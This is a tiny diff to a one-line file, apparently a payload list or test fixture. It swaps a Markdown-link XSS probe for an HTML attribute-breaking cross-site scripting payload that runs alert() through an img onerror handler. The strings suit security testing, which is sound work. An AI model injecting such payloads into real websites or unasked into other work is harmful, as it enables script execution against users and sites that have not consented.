@@ -1,1 +1,1 @@
-[XSS](.alert(1);)
+"><img src=x onerror=alert(0);>
